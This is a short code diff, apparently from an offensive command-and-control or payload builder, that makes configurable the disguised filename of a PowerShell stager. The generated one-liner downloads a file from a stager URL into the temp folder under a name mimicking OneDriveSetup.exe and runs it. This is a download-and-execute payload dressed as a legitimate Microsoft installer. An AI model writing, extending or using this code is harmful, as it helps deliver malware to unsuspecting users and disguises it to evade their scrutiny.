@@ -141,8 +141,9 @@ class BuildMixin:
         if not s: return
         module_id = self._find_shell_module(s, url)
         if not module_id: return
+        stager_filename = cfg.get("stager_filename", "OneDriveSetup.exe")
         ps = (
-            f"$p='$env:TEMP\\OneDriveSetup.exe';"
+            f"$p='$env:TEMP\\{stager_filename}';"
             f"(New-Object Net.WebClient).DownloadFile('{stager_url}',$p);"
             f"Start-Process $p"
         )
